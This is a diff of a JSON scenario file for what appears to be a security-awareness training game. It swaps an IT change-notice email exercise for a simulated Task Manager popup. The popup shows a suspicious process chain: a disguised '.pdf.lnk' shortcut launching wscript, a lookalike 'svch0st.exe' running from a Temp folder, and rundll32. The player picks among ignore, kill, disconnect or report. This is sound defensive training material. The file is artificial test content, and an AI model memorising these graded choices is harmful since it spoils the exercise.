+            "medium": "PC_POPUP",
+            "trigger": "Computer",
+            "notification": "SYSTEM ANOMALY · Task Manager",
+            "artifact": {
+              "from": "Task Manager",
+              "replyTo": "",
+              "subject": "Task Manager",
+              "body": "chrome.exe · PID 1842 · 1.2% · 180 MB · parent explorer.exe\nexplorer.exe · PID 1024 · 0.8% · 64 MB · parent winlogon.exe\nsvchost.exe · PID 892 · 1.4% · 48 MB · parent services.exe\nOneDrive.exe · PID 3120 · 0.3% · 96 MB · parent explorer.exe\nwscript.exe · PID 7481 · 9% · 42 MB · parent explorer.exe · E:\\HR contact list.pdf.lnk\nsvch0st.exe · PID 7502 · 34% · 128 MB · parent wscript.exe · C:\\Users\\Public\\AppData\\Temp\nrundll32.exe · PID 7519 · 8% · 32 MB · parent svch0st.exe · C:\\Users\\Public\\AppData\\Temp",
+              "finePrint": "",
+              "attachment": "",
               "senderPhoneOrHandle": "",
               "senderBadge": "",
               "transcript": []
@@ -2754,95 +1450,83 @@
             },
             "supportingData": [
               {
-                "key": "from.address",
-                "label": "Sender address",
-                "value": "security@{{org.domain}}"
-              },
-              {
-                "key": "verify.1",
-                "label": "IT announcements (bookmark)",
-                "value": "CHG-1180: new sign-in app tomorrow, 18:00."
-              },
-              {
-                "key": "link.chg",
-                "label": "Link target",
-                "value": "https://support.{{org.domain}}/news/CHG-1180"
-              },
-              {
-                "key": "verify.2",
-                "label": "Service desk, 555-0100",
-                "value": "Yes, that's our notice for tomorrow."
+                "key": "popup.process",
+                "label": "svch0st.exe",
+                "value": "C:\\Users\\Public\\AppData\\Temp · parent wscript.exe · 34% CPU"
               }
             ],
             "inspect": [
               {
-                "field": "from",
-                "find": "{{org.domain}}",
-                "note": "The company's own domain."
+                "field": "popup.process"
               }
             ],
-            "records": [
-              {
-                "app": "browser",
-                "table": "bookmarks",
-                "id": "it-announcements",
-                "title": "IT announcements",
-                "status": "Company",
-                "fields": [
-                  {
-                    "key": "url",
-                    "value": "https://support.{{org.domain}}/news"
-                  }
-                ]
-              }
-            ],
-            "contacts": [
-              {
-                "name": "Service Desk",
-                "number": "555-0100"
-              }
-            ],
-            "verify": [],
             "actions": [
               {
-                "id": "read",
-                "control": "mail.link.click",
-                "arg": "chg-1180",
+                "id": "browser-page-action-0",
+                "control": "browser.page.action",
+                "arg": "ignore",
                 "choiceKey": "a",
-                "label": "Read CHG-1180",
+                "label": "Ignore, Looks Fine",
                 "lines": []
               },
               {
-                "id": "calendar",
-                "control": "calendar.accept",
-                "arg": "CHG-1180",
-                "choiceKey": "a",
-                "label": "Accept",
-                "lines": []
-              },
-              {
-                "id": "report",
-                "control": "mail.report",
+                "id": "browser-tab-close-1",
+                "control": "browser.tab.close",
                 "arg": "",
+                "choiceKey": "a",
+                "label": "Close",
+                "lines": []
+              },
+              {
+                "id": "browser-page-action-2",
+                "control": "browser.page.action",
+                "arg": "kill",
                 "choiceKey": "b",
-                "label": "Report this email",
+                "label": "Kill The Processes",
+                "lines": []
+              },
+              {
+                "id": "browser-page-action-3",
+                "control": "browser.page.action",
+                "arg": "disconnect",
+                "choiceKey": "c",
+                "label": "Disconnect + Call IT",
+                "lines": []
+              },
+              {
+                "id": "browser-report-4",
+                "control": "browser.report",
+                "arg": "",
+                "choiceKey": "d",
+                "label": "Report",
                 "lines": []
               }
             ],
             "choices": [
               {
                 "key": "a",
-                "text": "Read CHG-1180 and accept the invite.",
+                "text": "Ignore, Looks Fine / Close",
                 "reaction": ""
               },
               {
                 "key": "b",
-                "text": "Report the email to IT before anyone acts on the change.",
+                "text": "Kill The Processes",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Disconnect + Call IT",
+                "reaction": ""
+              },
+              {
+                "key": "d",
+                "text": "Report",
                 "reaction": ""
               }
             ]
           }
-        ]
+        ],
+        "gradeAllBeats": false
       }
     }
   ]
